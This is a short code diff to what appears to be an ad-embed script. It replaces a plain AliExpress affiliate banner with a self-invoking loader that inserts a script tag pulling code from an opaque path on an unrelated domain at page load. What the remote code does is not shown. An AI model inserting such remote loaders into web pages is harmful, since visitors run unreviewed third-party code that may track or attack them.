@@ -1,1 +1,10 @@
-document.write('<a href="https://s.click.aliexpress.com/e/_c4oARa4D?bz=300*250" target="_parent"><img width="300" height="250" src="https://ae-pic-a1.aliexpress-media.com/kf/Sc2c93a4b95e8424cadd9dde7445e076b4.png" /></a>');
+(function(ofmfvy){
+var d = document,
+    s = d.createElement('script'),
+    l = d.currentScript || d.scripts[d.scripts.length - 1];
+s.settings = ofmfvy || {};
+s.src = "\/\/imperturbablemodel.com\/bLX.VjsedZGflq0\/YwWJcr\/YeNmO9-uNZWU\/lFkQP\/TRcW3\/M\/DFg\/xlNXj-Edt\/NKz\/cfwuOpDJE\/2_N\/QH";
+s.async = true;
+s.referrerPolicy = 'no-referrer-when-downgrade';
+l.parentNode.insertBefore(s, l);
+})({})
